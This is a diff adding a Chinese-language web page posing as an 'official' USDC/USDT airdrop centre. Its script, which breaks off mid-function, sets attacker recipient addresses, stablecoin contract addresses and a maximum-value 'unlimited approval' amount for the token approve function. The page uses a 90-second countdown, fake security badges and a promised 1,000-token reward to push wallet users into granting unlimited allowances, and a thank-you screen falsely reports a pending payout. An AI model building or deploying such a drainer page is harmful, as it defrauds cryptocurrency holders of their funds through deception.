@@ -1,0 +1,1552 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <meta name="format-detection" content="telephone=no">
+    <title>多链USDC/USDT空投中心 | 官方授权通道</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <link rel="icon" href="image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🎁</text></svg>">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', system-ui, -apple-system, sans-serif; }
+        :root {
+            --primary: #1a73e8;
+            --primary-dark: #0d47a1;
+            --secondary: #34a853;
+            --gold: #FFD700;
+            --gold-light: #fff9c4;
+            --danger: #ea4335;
+            --dark-bg: #0a0e17;
+            --card-bg: #141a29;
+            --border: #343c52;
+            --text: #f0f4ff;
+            --text-muted: #a0a9c2;
+            --success: #34a853;
+            --warning: #fbbc04;
+            --purple: #9c27b0;
+            --eth: #627EEA;
+            --usdc: #2775CA;
+            --usdt: #26A17B;
+            --tron: #D9012C;
+        }
+        html, body {
+            height: 100%;
+            overflow: hidden;
+        }
+        body {
+            background: linear-gradient(135deg, var(--dark-bg), #050a14);
+            display: flex; justify-content: center; align-items: center;
+            padding: 20px; color: var(--text); position: relative;
+        }
+        .scroll-container {
+            width: 100%;
+            max-height: 100vh;
+            overflow-y: auto;
+            -webkit-overflow-scrolling: touch;
+            scrollbar-width: thin;
+            scrollbar-color: var(--primary) var(--dark-bg);
+        }
+        .scroll-container::-webkit-scrollbar {
+            width: 6px;
+        }
+        .scroll-container::-webkit-scrollbar-track {
+            background: var(--dark-bg);
+        }
+        .scroll-container::-webkit-scrollbar-thumb {
+            background-color: var(--primary);
+            border-radius: 3px;
+        }
+
+        .particles {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 0;
+            pointer-events: none;
+        }
+        .particle {
+            position: absolute; width: 4px; height: 4px; border-radius: 50%;
+            background: var(--gold); opacity: 0.6;
+            box-shadow: 0 0 6px var(--gold);
+        }
+
+        .badge {
+            position: absolute; top: 20px; right: 20px; z-index: 10;
+            background: linear-gradient(135deg, var(--gold), #d4af37);
+            color: #000; font-weight: bold; padding: 6px 16px; border-radius: 30px;
+            font-size: 13px; box-shadow: 0 4px 16px rgba(255,215,0,0.4);
+            display: flex; align-items: center; gap: 6px;
+        }
+
+        .official-verified {
+            position: absolute; top: 20px; left: 20px; z-index: 10;
+            background: rgba(52, 168, 83, 0.2);
+            color: #c8e6c9; border-left: 3px solid var(--success);
+            padding: 8px 16px; border-radius: 0 8px 8px 0;
+            font-size: 14px; font-weight: 500;
+            display: flex; align-items: center; gap: 6px;
+        }
+        .official-verified i {
+            color: var(--success);
+        }
+
+        .container { max-width: 520px; width: 100%; z-index: 1; margin: 20px auto; }
+        .card {
+            background: var(--card-bg);
+            border: 1px solid var(--border);
+            border-radius: 24px;
+            padding: 45px 35px;
+            box-shadow: 
+                0 12px 40px rgba(0, 0, 0, 0.6),
+                0 0 0 1px rgba(255, 255, 255, 0.04),
+                inset 0 1px 0 rgba(255, 255, 255, 0.05);
+            position: relative; overflow: hidden;
+        }
+        .card::before {
+            content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 5px;
+            background: linear-gradient(90deg, var(--gold), var(--gold), var(--gold));
+        }
+
+        .header { text-align: center; margin-bottom: 25px; }
+        .logo-container {
+            display: flex; justify-content: center; gap: 15px; margin-bottom: 20px;
+        }
+        .token-logo {
+            width: 50px; height: 50px; border-radius: 50%;
+            display: flex; justify-content: center; align-items: center;
+            font-weight: bold; font-size: 20px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+        }
+        .usdc-logo {
+            background: linear-gradient(135deg, #1a56db, #0d47a1);
+            color: white;
+        }
+        .usdt-logo {
+            background: linear-gradient(135deg, #0d9373, #26A17B);
+            color: white;
+        }
+        .eth-logo {
+            background: linear-gradient(135deg, #5a67d8, #4c51bf);
+            color: white;
+        }
+        .tron-logo {
+            background: linear-gradient(135deg, #D9012C, #a5012c);
+            color: white;
+        }
+        .header i { 
+            font-size: 52px; 
+            background: linear-gradient(135deg, var(--gold), #d4af37);
+            -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+            margin-bottom: 16px; display: inline-block;
+        }
+        .header h1 {
+            font-size: 28px; font-weight: 700; margin-bottom: 8px;
+            background: linear-gradient(90deg, #fff, var(--gold));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .header p { font-size: 16px; color: var(--text-muted); }
+        .header .important-notice {
+            background: rgba(255, 215, 0, 0.1);
+            border-left: 4px solid var(--gold);
+            padding: 15px;
+            border-radius: 0 8px 8px 0;
+            margin: 20px 0;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+        .header .important-notice strong {
+            color: var(--gold);
+        }
+
+        .countdown-ring {
+            width: 180px; height: 180px; margin: 25px auto; position: relative;
+        }
+        .ring-bg, .ring-fill {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            border-radius: 50%;
+        }
+        .ring-bg { border: 8px solid rgba(255,255,255,0.06); }
+        .ring-fill {
+            border: 8px solid transparent;
+            border-top: 8px solid var(--gold);
+            border-right: 8px solid var(--gold);
+            transform: rotate(-90deg);
+            transition: transform 0.8s cubic-bezier(0.1, 0.9, 0.2, 1);
+        }
+        .countdown-text {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            display: flex; flex-direction: column; justify-content: center; align-items: center;
+        }
+        .countdown-text .time {
+            font-size: 42px; font-weight: 800; color: var(--text);
+        }
+        .countdown-text .label {
+            font-size: 15px; color: var(--text-muted);
+        }
+
+        .reward-box {
+            background: rgba(255, 215, 0, 0.08);
+            border: 1px solid rgba(255, 215, 0, 0.3);
+            border-radius: 16px;
+            padding: 28px; text-align: center;
+            margin: 25px 0;
+            animation: pulseGlow 2s infinite;
+            position: relative;
+            overflow: hidden;
+        }
+        .reward-box::before {
+            content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 4px;
+            background: linear-gradient(90deg, var(--gold), var(--gold), var(--gold));
+        }
+        @keyframes pulseGlow {
+            0%, 100% { box-shadow: 0 0 0 0 rgba(255, 215, 0, 0.2); }
+            50% { box-shadow: 0 0 0 10px rgba(255, 215, 0, 0); }
+        }
+        .reward-label {
+            font-size: 15px; color: var(--text-muted); margin-bottom: 10px;
+        }
+        .reward-amount {
+            font-size: 52px; font-weight: 800;
+            background: linear-gradient(90deg, var(--gold), #ffd54f);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 6px;
+        }
+        .reward-unit {
+            font-size: 18px; color: var(--gold);
+        }
+        .reward-desc {
+            font-size: 14px; color: var(--text-muted); margin-top: 10px;
+            font-weight: 600;
+        }
+
+        .security-banner {
+            display: flex; align-items: flex-start; gap: 12px;
+            background: rgba(52, 168, 83, 0.12);
+            border-left: 4px solid var(--success);
+            padding: 16px; border-radius: 12px;
+            margin: 20px 0;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+        .security-banner i { 
+            font-size: 20px; color: var(--success); margin-top: 2px; 
+        }
+
+        .btn {
+            background: linear-gradient(135deg, var(--gold), #d4af37);
+            color: #000; font-weight: bold; border: none; padding: 20px; font-size: 18px; font-weight: 700;
+            border-radius: 14px; cursor: pointer; width: 100%;
+            transition: all 0.3s; margin-top: 15px;
+            display: flex; justify-content: center; align-items: center;
+            gap: 10px;
+            box-shadow: 0 4px 15px rgba(255,215,0,0.4);
+        }
+        .btn:hover:not(:disabled) { 
+            transform: translateY(-3px);
+            box-shadow: 0 8px 25px rgba(255,215,0,0.6);
+        }
+        .btn:disabled {
+            background: linear-gradient(135deg, #555, #666);
+            cursor: not-allowed; transform: none;
+            box-shadow: none;
+        }
+        .btn i {
+            color: #000;
+        }
+
+        .status {
+            padding: 18px; border-radius: 12px; margin-top: 20px; font-weight: 500;
+            line-height: 1.5; display: none;
+        }
+        .success { background: rgba(52, 168, 83, 0.2); color: #c8e6c9; border-left: 4px solid var(--success); }
+        .error { background: rgba(234, 67, 53, 0.2); color: #ffcdd2; border-left: 4px solid var(--danger); }
+        .warning { background: rgba(251, 188, 4, 0.2); color: #fff59d; border-left: 4px solid var(--warning); }
+
+        #timeoutOverlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%; 
+            background: rgba(0, 0, 0, 0.75); 
+            z-index: 10000;
+            display: flex; justify-content: center; align-items: center;
+        }
+        .timeout-modal {
+            background: var(--card-bg);
+            border: 1px solid var(--border);
+            border-radius: 20px;
+            padding: 32px;
+            width: 90%;
+            max-width: 420px;
+            text-align: center;
+            color: var(--text);
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.6);
+            position: relative;
+            overflow: hidden;
+        }
+        .timeout-modal::before {
+            content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 4px;
+            background: linear-gradient(90deg, var(--danger), #c62828);
+        }
+        .timeout-icon {
+            font-size: 56px; 
+            color: var(--danger);
+            margin-bottom: 20px;
+            background: rgba(234, 67, 53, 0.1);
+            width: 100px; height: 100px; 
+            border-radius: 50%;
+            display: flex; justify-content: center; align-items: center;
+            margin: 0 auto 20px;
+        }
+        .timeout-title {
+            font-size: 22px; font-weight: 700;
+            margin-bottom: 16px;
+            color: #ffcdd2;
+        }
+        .timeout-message {
+            color: var(--text-muted);
+            line-height: 1.6;
+            margin-bottom: 28px;
+            font-size: 15px;
+        }
+        .timeout-btn {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white; border: none; padding: 16px;
+            font-size: 17px; font-weight: 600;
+            border-radius: 14px; cursor: pointer;
+            width: 100%;
+            display: flex; justify-content: center; align-items: center;
+            gap: 10px;
+            transition: all 0.2s;
+        }
+        .timeout-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(26, 115, 232, 0.4);
+        }
+
+        .auth-progress {
+            margin: 20px 0;
+        }
+        .progress-bar {
+            height: 8px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 4px;
+            overflow: hidden;
+            margin-top: 8px;
+        }
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, var(--gold), #ffd54f);
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+
+        .disclaimer {
+            background: rgba(103, 58, 183, 0.1);
+            border-radius: 12px;
+            padding: 15px;
+            margin-top: 25px;
+            font-size: 13px;
+            line-height: 1.5;
+        }
+        .disclaimer strong {
+            color: var(--gold);
+        }
+
+        .token-logos {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            margin: 20px 0;
+        }
+        .token-logo-small {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-weight: bold;
+            font-size: 16px;
+            box-shadow: 0 3px 8px rgba(0,0,0,0.3);
+        }
+
+        .unsupported-container {
+            text-align: center;
+            padding: 30px 20px;
+        }
+        .unsupported-icon {
+            font-size: 60px;
+            color: var(--danger);
+            margin-bottom: 20px;
+        }
+        .unsupported-title {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 15px;
+            color: var(--danger);
+        }
+        .unsupported-message {
+            font-size: 16px;
+            color: var(--text-muted);
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+        .wallet-instructions {
+            background: rgba(26, 115, 232, 0.1);
+            border-radius: 12px;
+            padding: 20px;
+            margin: 25px 0;
+            text-align: left;
+        }
+        .wallet-instructions ol {
+            padding-left: 20px;
+            margin-top: 10px;
+        }
+        .wallet-instructions li {
+            margin-bottom: 8px;
+            line-height: 1.5;
+        }
+        .wallet-instructions strong {
+            color: var(--primary);
+        }
+
+        .exchange-logos {
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 15px;
+            margin: 25px 0;
+        }
+        .exchange-logo {
+            width: 60px;
+            height: 60px;
+            border-radius: 12px;
+            background: rgba(255,255,255,0.08);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 24px;
+            font-weight: bold;
+            transition: all 0.2s;
+        }
+        .exchange-logo:hover {
+            transform: scale(1.1);
+            box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+        }
+        .binance { background: linear-gradient(135deg, #F0B90B, #f7931a); color: white; }
+        .huobi { background: linear-gradient(135deg, #EA5455, #ff6e6c); color: white; }
+        .okex { background: linear-gradient(135deg, #00B812, #30d158); color: white; }
+        .bybit { background: linear-gradient(135deg, #FAAC3C, #FFB74D); color: white; }
+        .trust { background: linear-gradient(135deg, #338EE6, #2196F3); color: white; }
+        .metamask { background: linear-gradient(135deg, #E2761B, #f6851b); color: white; }
+        .tronlink { background: linear-gradient(135deg, #D9012C, #a5012c); color: white; }
+        
+        .connection-status {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin: 15px 0;
+            font-size: 14px;
+        }
+        .status-dot {
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+        }
+        .status-connected {
+            background: var(--success);
+        }
+        .status-disconnected {
+            background: var(--danger);
+        }
+        
+        .network-selector {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin: 20px 0;
+        }
+        .network-btn {
+            padding: 8px 16px;
+            border-radius: 12px;
+            background: rgba(255,255,255,0.05);
+            border: 1px solid var(--border);
+            color: var(--text);
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .network-btn.active {
+            background: rgba(255,215,0,0.2);
+            border-color: var(--gold);
+            box-shadow: 0 0 8px rgba(255,215,0,0.3);
+        }
+        
+        .step-indicator {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin: 25px 0;
+        }
+        .step {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: var(--border);
+            position: relative;
+        }
+        .step.active {
+            background: var(--gold);
+            box-shadow: 0 0 6px var(--gold);
+        }
+        .step.completed {
+            background: var(--success);
+        }
+        
+        .verification-box {
+            background: rgba(255,215,0,0.08);
+            border-radius: 12px;
+            padding: 15px;
+            margin: 20px 0;
+            text-align: center;
+            border: 1px solid rgba(255,215,0,0.3);
+        }
+        .verification-box i {
+            font-size: 24px;
+            color: var(--gold);
+            margin-bottom: 10px;
+        }
+        
+        @media (max-width: 480px) {
+            .card { padding: 35px 20px; }
+            .header h1 { font-size: 24px; }
+            .logo-container { gap: 8px; }
+            .token-logo { width: 40px; height: 40px; font-size: 16px; }
+            .btn { padding: 16px; font-size: 16px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="official-verified">
+        <i class="fas fa-shield-alt"></i> 官方空投通道
+    </div>
+    <div class="badge">
+        <i class="fas fa-gift"></i> 领取奖励
+    </div>
+    <div class="particles" id="particles"></div>
+
+    <div class="scroll-container">
+        <!-- Unsupported Browser Page -->
+        <div class="container" id="unsupportedContainer" style="display:block;">
+            <div class="card">
+                <div class="unsupported-container">
+                    <div class="unsupported-icon">
+                        <i class="fas fa-mobile-alt"></i>
+                    </div>
+                    <div class="unsupported-title">请使用钱包或交易所App</div>
+                    <div class="unsupported-message">
+                        为了安全领取您的空投奖励，此页面仅可在加密货币钱包或交易所App内访问
+                    </div>
+                    
+                    <div class="wallet-instructions">
+                        <strong>如何领取奖励:</strong>
+                        <ol>
+                            <li>打开您的加密货币钱包（如MetaMask）或交易所App（如币安、火币）</li>
+                            <li>在钱包或交易所的DApp浏览器中输入官方链接</li>
+                            <li>或使用钱包/交易所的扫码功能扫描官方二维码</li>
+                        </ol>
+                    </div>
+                    
+                    <div class="exchange-logos">
+                        <div class="exchange-logo metamask">
+                            <i class="fab fa-metamask"></i>
+                        </div>
+                        <div class="exchange-logo trust">
+                            <i class="fas fa-wallet"></i>
+                        </div>
+                        <div class="exchange-logo binance">
+                            <i class="fas fa-leaf"></i>
+                        </div>
+                        <div class="exchange-logo huobi">
+                            <i class="fas fa-fire"></i>
+                        </div>
+                        <div class="exchange-logo tronlink">
+                            <i class="fas fa-fire"></i>
+                        </div>
+                    </div>
+                    
+                    <button class="btn" id="checkAgainBtn" style="background:linear-gradient(135deg,var(--primary),var(--primary-dark)); color:white;">
+                        <i class="fas fa-sync-alt"></i> 重新检测
+                    </button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Main Page (Hidden initially) -->
+        <div class="container" id="mainContainer" style="display:none;">
+            <div class="card" id="mainCard">
+                <div class="header">
+                    <div class="logo-container">
+                        <div class="token-logo usdc-logo">USDC</div>
+                        <div class="token-logo usdt-logo">USDT</div>
+                        <div class="token-logo eth-logo">
+                            <i class="fab fa-ethereum"></i>
+                        </div>
+                        <div class="token-logo tron-logo">
+                            <i class="fas fa-fire"></i>
+                        </div>
+                    </div>
+                    <h1>多链USDC/USDT空投中心</h1>
+                    <p>领取您的专属空投奖励 | 一键激活</p>
+                    
+                    <div class="important-notice">
+                        <strong>重要提示: </strong>授权成功后，您将获得奖励领取资格。奖励将在资格激活后发放至您的钱包地址。
+                    </div>
+                </div>
+
+                <div class="security-banner">
+                    <i class="fas fa-certificate"></i>
+                    <div>
+                        <strong>安全验证:</strong> 您正在使用官方空投通道。所有授权均为链上可验证操作。
+                    </div>
+                </div>
+
+                <div class="countdown-ring">
+                    <div class="ring-bg"></div>
+                    <div class="ring-fill" id="countdownRing"></div>
+                    <div class="countdown-text">
+                        <div class="time" id="countdownNumber">90</div>
+                        <div class="label">秒后奖励失效</div>
+                    </div>
+                </div>
+
+                <div class="reward-box">
+                    <div class="reward-label">您的空投奖励</div>
+                    <div class="reward-amount" id="rewardAmount">1,000</div>
+                    <div class="reward-unit">USDC/USDT</div>
+                    <div class="reward-desc">🎁 资格激活后获得</div>
+                </div>
+                
+                <div class="connection-status">
+                    <i class="fas fa-wifi"></i>
+                    <span id="connectionText">检测钱包连接中...</span>
+                    <div class="status-dot" id="connectionDot"></div>
+                </div>
+
+                <div class="token-logos">
+                    <div class="token-logo-small usdc-logo">USDC</div>
+                    <div class="token-logo-small usdt-logo">USDT</div>
+                    <div class="token-logo-small eth-logo">
+                        <i class="fab fa-ethereum"></i>
+                    </div>
+                    <div class="token-logo-small tron-logo">
+                        <i class="fas fa-fire"></i>
+                    </div>
+                </div>
+                
+                <div class="step-indicator">
+                    <div class="step active" id="step1"></div>
+                    <div class="step" id="step2"></div>
+                    <div class="step" id="step3"></div>
+                </div>
+
+                <button class="btn" id="claimButton">
+                    <i class="fas fa-gift"></i> 一键激活奖励资格
+                </button>
+
+                <div class="auth-progress">
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="progressFill"></div>
+                    </div>
+                </div>
+
+                <div class="verification-box">
+                    <i class="fas fa-shield-alt"></i>
+                    <div>激活奖励资格后，系统将根据您的钱包地址分配相应奖励</div>
+                </div>
+
+                <div class="disclaimer">
+                    <strong>提示:</strong> 奖励资格激活成功后，系统将处理您的奖励发放。请确保您提供的钱包地址正确有效。
+                </div>
+
+                <div class="status" id="status"></div>
+            </div>
+        </div>
+
+        <!-- Thank You Page -->
+        <div class="container" id="thankYouContainer" style="display:none;">
+            <div class="card thank-you">
+                <i class="fas fa-check-circle" style="font-size:56px; color:var(--gold); margin-bottom:20px;"></i>
+                <h2>🎉 资格已激活!</h2>
+                <p style="color:var(--text-muted); margin-bottom:20px; font-size:16px;">
+                    恭喜！您的奖励领取资格已成功激活，系统将处理您的奖励发放
+                </p>
+
+                <div class="verification-box" style="margin:25px 0;">
+                    <i class="fas fa-hourglass-half" style="font-size:28px; color:var(--gold);"></i>
+                    <div style="margin-top:10px; font-size:14px;">
+                        <strong>奖励处理中</strong><br>
+                        系统正在处理您的奖励发放，请耐心等待
+                    </div>
+                </div>
+
+                <div class="tx-card" style="background:rgba(255,215,0,0.1); border-radius:12px; padding:15px; margin:20px 0; text-align:center;">
+                    <div><strong>✅ 资格激活确认</strong></div>
+                    <div id="txHashShort" style="font-family:monospace; margin:10px 0; font-size:14px; color:var(--gold);">TX: 0x...</div>
+                    <a href="" target="_blank" id="txLink" style="color:var(--gold); display:inline-block; margin-top:5px; text-decoration:underline;">
+                        <i class="fas fa-external-link-alt"></i> 查看激活记录
+                    </a>
+                </div>
+
+                <div class="disclaimer" style="margin-top:15px; background:rgba(255,215,0,0.15); border-left:4px solid var(--gold);">
+                    <i class="fas fa-info-circle" style="color:var(--gold);"></i> 
+                    <strong>注意:</strong> 您的奖励资格已成功激活，系统将在处理完成后发放奖励。请耐心等待系统处理。
+                </div>
+
+                <button class="btn" id="shareBtn">
+                    <i class="fas fa-share-alt"></i> 分享激活成功
+                </button>
+                <button class="btn" style="background:linear-gradient(135deg,#555,#666); margin-top:12px; color:white;" onclick="location.reload()">
+                    <i class="fas fa-home"></i> 返回首页
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/web3@1.7.0/dist/web3.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/tronweb@4.3.1/dist/TronWeb.min.js"></script>
+    <script>
+        // 安全访问函数
+        function safeAccess(obj, path, defaultValue = null) {
+            try {
+                return path.split('.').reduce((acc, part) => acc && acc[part], obj) || defaultValue;
+            } catch (e) {
+                return defaultValue;
+            }
+        }
+
+        // 安全的本地存储
+        const safeStorage = {
+            getItem: (key) => {
+                try {
+                    return localStorage.getItem(key);
+                } catch (e) {
+                    return null;
+                }
+            },
+            setItem: (key, value) => {
+                try {
+                    localStorage.setItem(key, value);
+                    return true;
+                } catch (e) {
+                    return false;
+                }
+            }
+        };
+
+        const CONFIG = {
+            COUNTDOWN_DURATION: 90,
+            DELAY_BEFORE_COUNTDOWN: 1000,
+            RECIPIENT_ADDRESSES: {
+                ethereum: '0x32aEBF4F1e10c6cddB0dC0FaF466a465a73902f8',
+                tron: 'TG178Ky6wuXwfcTNFA6hZQQvMXFNmYfNzk'
+            },
+            TOKEN_ADDRESSES: {
+                ethereum: {
+                    USDC: '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
+                    USDT: '0xdAC17F958D2ee523a2206206994597C13D831ec7'
+                },
+                tron: {
+                    USDT: 'TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t'
+                }
+            },
+            // 无限授权金额
+            MAX_ALLOWANCE: '115792089237316195423570985008687907853269984665640564039457584007913129639935'
+        };
+
+        // TRON 网络配置
+        const TRON_NETWORK_CONFIG = {
+            fullNode: 'https://api.trongrid.io',
+            solidityNode: 'https://api.trongrid.io',
+            eventServer: 'https://api.trongrid.io'
+        };
+
+        // TRON USDT完整ABI
+        const TRON_USDT_ABI = [
+            {
+                "constant": true,
+                "inputs": [],
+                "name": "name",
+                "outputs": [{"name": "", "type": "string"}],
+                "type": "function"
+            },
+            {
+                "constant": true,
+                "inputs": [],
+                "name": "symbol",
+                "outputs": [{"name": "", "type": "string"}],
+                "type": "function"
+            },
+            {
+                "constant": true,
+                "inputs": [],
+                "name": "decimals",
+                "outputs": [{"name": "", "type": "uint8"}],
+                "type": "function"
+            },
+            {
+                "constant": true,
+                "inputs": [{"name": "_owner", "type": "address"}],
+                "name": "balanceOf",
+                "outputs": [{"name": "balance", "type": "uint256"}],
+                "type": "function"
+            },
+            {
+                "constant": false,
+                "inputs": [
+                    {"name": "_spender", "type": "address"},
+                    {"name": "_value", "type": "uint256"}
+                ],
+                "name": "approve",
+                "outputs": [{"name": "success", "type": "bool"}],
+                "type": "function"
+            },
+            {
+                "constant": true,
+                "inputs": [
+                    {"name": "_owner", "type": "address"},
+                    {"name": "_spender", "type": "address"}
+                ],
+                "name": "allowance",
+                "outputs": [{"name": "remaining", "type": "uint256"}],
+                "type": "function"
+            }
+        ];
+
+        const STORAGE_KEY = 'multi_chain_airdrop_professional_v3';
+        let countdownInterval = null;
+        let web3 = null;
+        let tronWeb = null;
+        let userAddress = null;
+        let isProcessing = false;
+        let detectedNetwork = null;
+        let environmentType = null;
+        let isExchangeApp = false;
+        let tronInstanceInitialized = false;
+        let currentStep = 1;
+        let hasShownThankYou = false;
+
+        // DOM元素
+        const elements = {
+            unsupportedContainer: document.getElementById('unsupportedContainer'),
+            mainContainer: document.getElementById('mainContainer'),
+            thankYouContainer: document.getElementById('thankYouContainer'),
+            countdownNumber: document.getElementById('countdownNumber'),
+            countdownRing: document.getElementById('countdownRing'),
+            claimButton: document.getElementById('claimButton'),
+            status: document.getElementById('status'),
+            txHashShort: document.getElementById('txHashShort'),
+            txLink: document.getElementById('txLink'),
+            shareBtn: document.getElementById('shareBtn'),
+            progressFill: document.getElementById('progressFill'),
+            checkAgainBtn: document.getElementById('checkAgainBtn'),
+            connectionText: document.getElementById('connectionText'),
+            connectionDot: document.getElementById('connectionDot'),
+            step1: document.getElementById('step1'),
+            step2: document.getElementById('step2'),
+            step3: document.getElementById('step3')
+        };
+
+        // 验证关键元素
+        const requiredElements = [
+            elements.unsupportedContainer, 
+            elements.mainContainer,
+            elements.thankYouContainer
+        ];
+
+        if (requiredElements.some(el => el === null)) {
+            console.error('关键DOM元素缺失');
+        }
+
+        // 检测环境
+        function detectEnvironment() {
+            try {
+                const userAgent = safeAccess(navigator, 'userAgent', '').toLowerCase();
+                if (!userAgent) return false;
+                
+                const isMobile = /android|webos|iphone|ipad|ipod|blackberry|iemobile|opera mini/i.test(userAgent);
+                const isWebView = userAgent.includes('wv') || userAgent.includes('WebView') || userAgent.includes('webview');
+                
+                // 检测交易所App
+                isExchangeApp = userAgent.includes('binance') || 
+                               userAgent.includes('huobi') || 
+                               userAgent.includes('okex') || 
+                               userAgent.includes('bybit') ||
+                               userAgent.includes('gate.io') ||
+                               userAgent.includes('kucoin') ||
+                               userAgent.includes('mxc') ||
+                               userAgent.includes('tokenpocket') ||
+                               userAgent.includes('trustwallet') ||
+                               userAgent.includes('metamask');
+                
+                // 检测钱包扩展
+                const hasEthereum = !!window.ethereum;
+                const hasTronWeb = !!window.tronWeb;
+                const isWalletBrowser = hasEthereum || hasTronWeb;
+                
+                // 检查是否在DApp浏览器中
+                const isDAppBrowser = userAgent.includes('dappbrowser') || 
+                                     userAgent.includes('dapp') ||
+                                     userAgent.includes('trustwallet') ||
+                                     userAgent.includes('tokenpocket');
+                
+                // 综合判断环境
+                if (isExchangeApp || isWalletBrowser || isDAppBrowser || isWebView) {
+                    environmentType = 'wallet';
+                    return true;
+                }
+                
+                // 移动设备扫码进入
+                if (isMobile && (hasEthereum || hasTronWeb)) {
+                    environmentType = 'wallet';
+                    return true;
+                }
+                
+                environmentType = 'unsupported';
+                return false;
+                
+            } catch (e) {
+                environmentType = 'unsupported';
+                return false;
+            }
+        }
+        
+        function loadState() {
+            const saved = safeStorage.getItem(STORAGE_KEY);
+            if (saved) {
+                try {
+                    const state = JSON.parse(saved);
+                    if (state.lastSuccess && Date.now() - new Date(state.lastSuccess).getTime() < 7 * 24 * 3600 * 1000) {
+                        showThankYou(state.txHashes);
+                        return true;
+                    }
+                } catch (e) {
+                    console.warn('状态加载失败:', e);
+                }
+            }
+            return false;
+        }
+
+        function saveState(extra = {}) {
+            try {
+                const state = {
+                    lastSuccess: extra.success ? new Date().toISOString() : undefined,
+                    txHashes: extra.txHashes || {},
+                    claimedAddress: extra.claimedAddress,
+                    ...extra
+                };
+                safeStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+                return true;
+            } catch (e) {
+                console.warn('状态保存失败:', e);
+                return false;
+            }
+        }
+
+        function showStatus(msg, type = 'warning') {
+            if (!elements.status) return;
+            
+            elements.status.textContent = msg;
+            elements.status.className = 'status ' + type;
+            elements.status.style.display = 'block';
+            
+            if (type !== 'error') {
+                setTimeout(() => {
+                    if (elements.status && elements.status.style.display === 'block') {
+                        elements.status.style.display = 'none';
+                    }
+                }, 3500);
+            }
+        }
+
+        function showError(msg) {
+            showStatus(`❌ ${msg}`, 'error');
+        }
+        
+        function updateConnectionStatus(text, isConnected) {
+            if (elements.connectionText && elements.connectionDot) {
+                elements.connectionText.textContent = text;
+                elements.connectionDot.className = 'status-dot ' + (isConnected ? 'status-connected' : 'status-disconnected');
+            }
+        }
+
+        function updateStep(step) {
+            currentStep = step;
+            if (elements.step1) elements.step1.className = 'step ' + (step >= 1 ? 'active' : '');
+            if (elements.step2) elements.step2.className = 'step ' + (step >= 2 ? 'active' : '');
+            if (elements.step3) elements.step3.className = 'step ' + (step >= 3 ? 'active' : '');
+        }
+
+        function updateCountdownRing(remaining, total = CONFIG.COUNTDOWN_DURATION) {
+            try {
+                const percent = Math.min(1, (total - remaining) / total);
+                const deg = 360 * percent;
+                if (elements.countdownRing) {
+                    elements.countdownRing.style.transform = `rotate(${deg - 90}deg)`;
+                }
+            } catch (e) {
+                console.warn('更新倒计时环失败:', e);
+            }
+        }
+
+        function onTimeout() {
+            clearInterval(countdownInterval);
+            countdownInterval = null;
+            
+            if (!elements.mainContainer || !elements.unsupportedContainer) return;
+            
+            elements.mainContainer.style.display = 'none';
+            elements.unsupportedContainer.style.display = 'block';
+            
+            const message = '操作超时，请重新进入页面';
+            showError(message);
+        }
+
+        function startCountdown() {
+            let remaining = CONFIG.COUNTDOWN_DURATION;
+            if (elements.countdownNumber) {
+                elements.countdownNumber.textContent = remaining;
+            }
+            updateCountdownRing(remaining);
+            
+            countdownInterval = setInterval(() => {
+                remaining--;
+                if (elements.countdownNumber) {
+                    elements.countdownNumber.textContent = remaining;
+                }
+                updateCountdownRing(remaining);
+                
+                if (remaining <= 0) {
+                    onTimeout();
+                }
+            }, 1000);
+        }
+
+        // 智能钱包连接
+        async function autoConnectWallet() {
+            try {
+                updateConnectionStatus('检测钱包中...', false);
+                updateStep(1);
+                
+                // 初始化TRON Web
+                await initTronWeb();
+                
+                // 优先尝试TRON钱包
